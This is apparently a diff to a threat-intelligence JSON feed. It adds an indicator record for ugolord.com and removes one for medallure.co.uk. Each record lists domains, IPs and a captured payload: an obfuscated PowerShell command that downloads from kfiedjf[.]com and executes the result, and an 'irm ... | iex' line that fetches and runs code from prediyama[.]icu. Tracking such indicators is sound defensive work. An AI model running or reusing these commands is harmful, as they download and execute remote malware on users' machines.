@@ -1,5 +1,23 @@
 [
   {
+    "UrlDomain": "ugolord.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "104.21.53.114"
+    ],
+    "Related": [
+      {
+        "Value": "kfiedjf.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "powershell \"function env { param($t) & (\\\"{1}{0}\\\" -f 'ex','i') $t } $d = env(\\\"$(-join 'ovni'[-1..-4])ke-we$(-join 'uqerb'[-1..-5])est -ur$(-join '/:sptth i'[-1..-9])/kfiedjf[.]com/CQi1` `-useb$(-join 'srapcisa'[-1..-8])ing\\\"); env $d.Content\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxruh8sv05790omlq5y6p7uf",
+    "ScannedAt": "2026-12-17T17:40:06.823000+00:00"
+  },
+  {
     "UrlDomain": "uskylimited.com",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -15749,24 +15767,5 @@
     ],
     "ReportId": "cmxf0gi2k00550omlgnmi6nag",
     "ScannedAt": "2026-12-08T18:06:29.509000+00:00"
-  },
-  {
-    "UrlDomain": "medallure.co.uk",
-    "DeliveryUrl": [
-      "prediyama.icu"
-    ],
-    "PayloadUrl": [
-      "https://prediyama.icu/FAu_x0_QzXk3XiJn=668583d4c8b25df4"
-    ],
-    "IP": [
-      "160.153.0.68"
-    ],
-    "Related": [],
-    "Payload": "irm 'https://prediyama[.]icu/FAu_x0_QzXk3XiJn=668583d4c8b25df4' | iex;",
-    "ResolvedDownloadUrl": [
-      "https://prediyama.icu/FAu_x0_QzXk3XiJn=668583d4c8b25df4"
-    ],
-    "ReportId": "cmxf00957000e0omlyp4e670t",
-    "ScannedAt": "2026-12-08T17:53:51.402000+00:00"
   }
 ]
